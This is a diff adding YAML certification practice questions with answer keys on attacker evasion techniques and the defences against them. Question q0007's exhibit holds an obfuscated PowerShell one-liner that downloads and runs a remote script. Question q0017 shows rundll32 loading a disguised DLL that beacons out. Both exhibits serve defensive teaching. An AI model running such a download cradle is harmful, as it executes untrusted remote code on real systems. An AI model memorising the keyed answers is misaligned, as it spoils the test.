@@ -1,0 +1,509 @@
+certification: ccnacbr-200-201-v1.2
+topic: '2.9'
+questions:
+- id: ccnacbr-200-201-v1.2-2.9-q0001
+  difficulty: easy
+  type: single
+  question: What is the purpose of evasion techniques used by attackers?
+  choices:
+  - id: A
+    text: Avoiding detection by security controls and analysts
+    explanation: Correct. Evasion hides malicious activity.
+  - id: B
+    text: Improving the performance of the victim's applications so that users do not notice slowdowns
+    explanation: Incorrect. Not the purpose.
+  - id: C
+    text: Patching vulnerabilities
+    explanation: Incorrect. Defensive activity.
+  - id: D
+    text: Backing up data
+    explanation: Incorrect. Defensive activity.
+  answer:
+  - A
+  explanation: MITRE ATT&CK groups these under Defense Evasion.
+  references: &id001
+  - https://attack.mitre.org/tactics/TA0005/
+  - https://attack.mitre.org/techniques/T1027/
+  - https://attack.mitre.org/techniques/T1090/
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0002
+  difficulty: easy
+  type: single
+  question: What is obfuscation?
+  choices:
+  - id: A
+    text: Deleting all files from a disk so that forensic tools cannot recover any evidence
+    explanation: Incorrect. That is destruction.
+  - id: B
+    text: Encrypting backups for compliance
+    explanation: Incorrect. That is protection.
+  - id: C
+    text: Compressing logs to save space
+    explanation: Incorrect. That is storage management.
+  - id: D
+    text: Making code or data hard to read or analyze while keeping its function
+    explanation: Correct. Obfuscation hides intent.
+  answer:
+  - D
+  explanation: Examples include base64 encoding, string splitting and packing.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0003
+  difficulty: easy
+  type: single
+  question: How does a proxy help an attacker evade detection?
+  choices:
+  - id: A
+    text: It encrypts the hard drive of the victim's computer with a key held by the attacker
+    explanation: Incorrect. That is ransomware.
+  - id: B
+    text: It removes malware from memory
+    explanation: Incorrect. Not a proxy function.
+  - id: C
+    text: It hides the attacker's real IP behind an intermediate system
+    explanation: Correct. The target sees the proxy's address.
+  - id: D
+    text: It disables firewalls
+    explanation: Incorrect. Not a proxy function.
+  answer:
+  - C
+  explanation: Chains of proxies, VPNs or Tor complicate attribution.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0004
+  difficulty: easy
+  type: single
+  question: Which encoding is commonly used to obfuscate PowerShell commands?
+  choices:
+  - id: A
+    text: ROT13 applied by the Windows kernel automatically to every script launched from Explorer
+    explanation: Incorrect. Windows does not do that.
+  - id: B
+    text: Base64 with the -EncodedCommand parameter
+    explanation: Correct. Encoded commands hide readable script text.
+  - id: C
+    text: Morse code
+    explanation: Incorrect. Not used.
+  - id: D
+    text: ASCII art
+    explanation: Incorrect. Not used.
+  answer:
+  - B
+  explanation: Script block logging records the decoded content.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0005
+  difficulty: easy
+  type: single
+  question: How does encryption help attackers evade network detection?
+  choices:
+  - id: A
+    text: Encryption makes traffic invisible to every network device including routers that forward it
+    explanation: Incorrect. Routers still forward it.
+  - id: B
+    text: Payload signatures cannot match encrypted traffic
+    explanation: Correct. Content-based tools cannot see the data.
+  - id: C
+    text: Encryption deletes logs
+    explanation: Incorrect. It does not.
+  - id: D
+    text: Encryption reduces bandwidth
+    explanation: Incorrect. It does not.
+  answer:
+  - B
+  explanation: Defenders rely on metadata and endpoint visibility.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0006
+  difficulty: easy
+  type: single
+  question: What is a packer in malware?
+  choices:
+  - id: A
+    text: A tool that compresses or encrypts an executable to hide its code from static analysis
+    explanation: Correct. Packed code unpacks at runtime.
+  - id: B
+    text: A program that organizes files into folders on the desktop for the user
+    explanation: Incorrect. Not malware-related.
+  - id: C
+    text: A backup utility
+    explanation: Incorrect. Not malware-related.
+  - id: D
+    text: A network switch feature
+    explanation: Incorrect. Unrelated.
+  answer:
+  - A
+  explanation: High entropy and few imports suggest packing.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0007
+  difficulty: medium
+  type: scenario
+  question: Review the exhibit. What evasion technique is shown?
+  exhibit: |
+    cmd /c "p^o^w^e^r^s^h^e^l^l -w h -c "IEX ((New-Object Net.WebClient).DownloadString('ht'+'tp://198.51.100.8/a'))""
+  choices:
+  - id: A
+    text: A normal administrative script that installs approved software from the corporate repository
+    explanation: Incorrect. The style is evasive and uses an external IP.
+  - id: B
+    text: A buffer overflow
+    explanation: Incorrect. No memory corruption.
+  - id: C
+    text: DNS tunneling
+    explanation: Incorrect. No DNS use.
+  - id: D
+    text: Command-line obfuscation with caret escapes and string concatenation
+    explanation: Correct. The tricks break simple string matches.
+  answer:
+  - D
+  explanation: Normalizing command lines before matching defeats simple obfuscation.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0008
+  difficulty: medium
+  type: multiple
+  question: Which two techniques are forms of traffic tunneling used for evasion? (Choose two.)
+  choices:
+  - id: A
+    text: Carrying C2 inside DNS queries
+    explanation: Correct. DNS tunneling hides traffic in an allowed protocol.
+  - id: B
+    text: Using strong passwords
+    explanation: Incorrect. Not evasion.
+  - id: C
+    text: Wrapping RDP inside an SSH session
+    explanation: Correct. SSH tunneling hides the inner protocol.
+  - id: D
+    text: Applying security patches
+    explanation: Incorrect. Not evasion.
+  - id: E
+    text: Enabling logging
+    explanation: Incorrect. Not evasion.
+  answer:
+  - A
+  - C
+  explanation: Tunnels hide prohibited traffic inside permitted protocols.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0009
+  difficulty: medium
+  type: single
+  question: What is domain fronting?
+  choices:
+  - id: A
+    text: Registering a domain that looks like a well-known brand to host phishing pages for many months
+    explanation: Incorrect. That is typosquatting.
+  - id: B
+    text: Changing DNS records of a victim
+    explanation: Incorrect. That is DNS hijacking.
+  - id: C
+    text: Using a CDN's trusted domain in SNI while the HTTP Host header targets the attacker's site
+    explanation: Correct. The visible domain differs from the real one.
+  - id: D
+    text: Hosting malware on a USB drive
+    explanation: Incorrect. Unrelated.
+  answer:
+  - C
+  explanation: Many CDNs now block mismatched SNI/Host requests.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0010
+  difficulty: medium
+  type: single
+  question: What does "living off the land" mean in attack evasion?
+  choices:
+  - id: A
+    text: Hosting C2 servers on the victim's own network so that no external connections are needed at all
+    explanation: Incorrect. Not the definition.
+  - id: B
+    text: Physically living near the target
+    explanation: Incorrect. Not the definition.
+  - id: C
+    text: Using built-in system tools, such as PowerShell or certutil, to blend in
+    explanation: Correct. Legitimate tools attract less suspicion.
+  - id: D
+    text: Using only custom malware
+    explanation: Incorrect. The opposite.
+  answer:
+  - C
+  explanation: Detection focuses on unusual use of trusted binaries.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0011
+  difficulty: medium
+  type: single
+  question: Why do attackers use fast-flux DNS?
+  choices:
+  - id: A
+    text: To speed up website loading times for legitimate users across all regions
+    explanation: Incorrect. That is CDN purpose.
+  - id: B
+    text: To change the IPs behind a domain rapidly, frustrating IP blocking
+    explanation: Correct. Many short-lived records hide infrastructure.
+  - id: C
+    text: To encrypt DNS queries
+    explanation: Incorrect. That is DoH/DoT.
+  - id: D
+    text: To validate DNS records
+    explanation: Incorrect. That is DNSSEC.
+  answer:
+  - B
+  explanation: Low TTLs and many A records are fast-flux indicators.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0012
+  difficulty: medium
+  type: single
+  question: Which network evasion technique splits malicious payloads across many small packets?
+  choices:
+  - id: A
+    text: Fragmentation or segmentation evasion
+    explanation: Correct. Sensors that do not reassemble miss signatures.
+  - id: B
+    text: Port knocking used by administrators to open a hidden management port on a server
+    explanation: Incorrect. That is access control.
+  - id: C
+    text: NAT overload
+    explanation: Incorrect. Not evasion.
+  - id: D
+    text: Load balancing
+    explanation: Incorrect. Not evasion.
+  answer:
+  - A
+  explanation: IDS reassembly and normalization counter this technique.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0013
+  difficulty: medium
+  type: single
+  question: What is timestomping?
+  choices:
+  - id: A
+    text: Synchronizing clocks with an NTP server to keep logs consistent across all systems
+    explanation: Incorrect. That is good practice.
+  - id: B
+    text: Deleting old backups
+    explanation: Incorrect. Unrelated.
+  - id: C
+    text: Changing the time zone of a laptop
+    explanation: Incorrect. Not the technique.
+  - id: D
+    text: Altering file timestamps to hide when malware was created or modified
+    explanation: Correct. It misleads timeline analysis.
+  answer:
+  - D
+  explanation: Comparing multiple timestamp sources reveals timestomping.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0014
+  difficulty: medium
+  type: single
+  question: Why might attackers clear Windows event logs?
+  choices:
+  - id: A
+    text: To improve system performance so that the attack runs faster on the victim's computer
+    explanation: Incorrect. Not the main reason.
+  - id: B
+    text: To patch the system
+    explanation: Incorrect. Unrelated.
+  - id: C
+    text: To install updates
+    explanation: Incorrect. Unrelated.
+  - id: D
+    text: To remove evidence of their activity
+    explanation: Correct. Log clearing hides actions.
+  answer:
+  - D
+  explanation: Event ID 1102 records that the Security log was cleared.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0015
+  difficulty: medium
+  type: single
+  question: Which proxy-related technique chains multiple compromised hosts to relay attacker traffic?
+  choices:
+  - id: A
+    text: Split tunneling in a corporate remote access VPN client configuration
+    explanation: Incorrect. That is a VPN feature.
+  - id: B
+    text: Port mirroring
+    explanation: Incorrect. That is monitoring.
+  - id: C
+    text: Multi-hop proxying
+    explanation: Correct. Each hop hides the previous one.
+  - id: D
+    text: Spanning tree
+    explanation: Incorrect. Unrelated.
+  answer:
+  - C
+  explanation: Attribution requires cooperation across many networks.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0016
+  difficulty: medium
+  type: single
+  question: Which detection helps against base64-encoded PowerShell evasion?
+  choices:
+  - id: A
+    text: Disabling all Windows logging to reduce noise in the SIEM from PowerShell events
+    explanation: Incorrect. That removes visibility.
+  - id: B
+    text: PowerShell Script Block Logging (event ID 4104)
+    explanation: Correct. It logs the decoded script blocks.
+  - id: C
+    text: Using a larger monitor
+    explanation: Incorrect. Unrelated.
+  - id: D
+    text: Blocking ICMP
+    explanation: Incorrect. Unrelated.
+  answer:
+  - B
+  explanation: AMSI also scans scripts after deobfuscation.
+  references:
+  - https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_logging_windows
+  - https://attack.mitre.org/techniques/T1027/
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0017
+  difficulty: hard
+  type: scenario
+  question: Review the exhibit. Which evasion technique is most likely?
+  exhibit: |
+    Process: C:\Windows\System32\rundll32.exe
+    CommandLine: rundll32.exe C:\Users\Public\Libraries\thumbs.db,DllRegisterServer
+    Network: rundll32.exe -> 203.0.113.70:443 every 120 s
+  choices:
+  - id: A
+    text: A signed system binary loading a disguised DLL that beacons out
+    explanation: Correct. rundll32 is abused to run malicious DLLs.
+  - id: B
+    text: A legitimate thumbnail cache update performed by Windows Explorer for the Pictures folder
+    explanation: Incorrect. thumbs.db is not loaded with rundll32.
+  - id: C
+    text: A ransomware encryption process
+    explanation: Incorrect. No file encryption is shown.
+  - id: D
+    text: A DNS tunneling tool
+    explanation: Incorrect. Traffic is HTTPS.
+  answer:
+  - A
+  explanation: Signed binary proxy execution evades application allow lists.
+  references:
+  - https://attack.mitre.org/techniques/T1218/011/
+  - https://attack.mitre.org/tactics/TA0005/
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0018
+  difficulty: hard
+  type: multiple
+  question: Which two defensive measures reduce the effect of encryption-based evasion? (Choose two.)
+  choices:
+  - id: A
+    text: Disabling encryption on all websites
+    explanation: Incorrect. Not possible or desirable.
+  - id: B
+    text: TLS inspection at egress for managed devices
+    explanation: Correct. Decryption restores content visibility.
+  - id: C
+    text: Removing logging from proxies
+    explanation: Incorrect. Reduces visibility.
+  - id: D
+    text: Endpoint detection that observes behavior before encryption
+    explanation: Correct. Hosts see data before it is encrypted.
+  - id: E
+    text: Allowing all outbound ports
+    explanation: Incorrect. Increases risk.
+  answer:
+  - B
+  - D
+  explanation: Combine decryption where allowed with endpoint visibility.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0019
+  difficulty: hard
+  type: single
+  question: Why do attackers often use legitimate cloud services (file sharing, messaging APIs) for C2?
+  choices:
+  - id: A
+    text: Traffic goes to reputable domains that are rarely blocked
+    explanation: Correct. Trusted services blend in.
+  - id: B
+    text: Cloud services provide free decryption for defenders that want to inspect the attacker's traffic
+    explanation: Incorrect. They do not.
+  - id: C
+    text: Cloud services are always unencrypted
+    explanation: Incorrect. They use TLS.
+  - id: D
+    text: Defenders cannot see any connection to a cloud provider
+    explanation: Incorrect. Connections are visible.
+  answer:
+  - A
+  explanation: Behavioral analysis and CASB controls help detect abuse.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0020
+  difficulty: hard
+  type: single
+  question: An IDS misses an exploit because the attacker sent overlapping TCP segments with different data. Which defense
+    addresses this?
+  choices:
+  - id: A
+    text: Increasing the IDS signature count to cover more exploit variations from public sources
+    explanation: Incorrect. Signatures do not fix reassembly ambiguity.
+  - id: B
+    text: Disabling TCP on the network
+    explanation: Incorrect. Not possible.
+  - id: C
+    text: Moving the IDS to another VLAN
+    explanation: Incorrect. Placement does not fix interpretation.
+  - id: D
+    text: Stream reassembly and normalization matching target OS behavior
+    explanation: Correct. The sensor must interpret segments like the target.
+  answer:
+  - D
+  explanation: Target-based reassembly policies reduce insertion and evasion attacks.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0021
+  difficulty: hard
+  type: single
+  question: Which statement about sandbox evasion is correct?
+  choices:
+  - id: A
+    text: Sandboxes always detect malware because malware cannot detect virtualization in any way
+    explanation: Incorrect. Malware can detect it.
+  - id: B
+    text: Sandbox evasion only works on Linux
+    explanation: Incorrect. It works on many platforms.
+  - id: C
+    text: Malware may check for virtual machines or user activity and stay dormant
+    explanation: Correct. Environment checks avoid analysis.
+  - id: D
+    text: Sandbox evasion requires physical access
+    explanation: Incorrect. It is built into the code.
+  answer:
+  - C
+  explanation: Longer runtimes and realistic sandboxes improve detection.
+  references: *id001
+  source: original
+- id: ccnacbr-200-201-v1.2-2.9-q0022
+  difficulty: hard
+  type: single
+  question: A proxy log shows a host using a residential proxy service to reach a cloud admin portal. Why is this a concern?
+  choices:
+  - id: A
+    text: Residential proxies speed up cloud management tasks and are recommended for administrators
+    explanation: Incorrect. Not a reason.
+  - id: B
+    text: It hides the real source and may bypass location-based controls
+    explanation: Correct. Residential IPs look like ordinary users.
+  - id: C
+    text: It improves MFA security
+    explanation: Incorrect. It does not.
+  - id: D
+    text: It is required by cloud providers
+    explanation: Incorrect. It is not.
+  answer:
+  - B
+  explanation: Conditional access should consider anonymizers and device compliance.
+  references: *id001
+  source: original
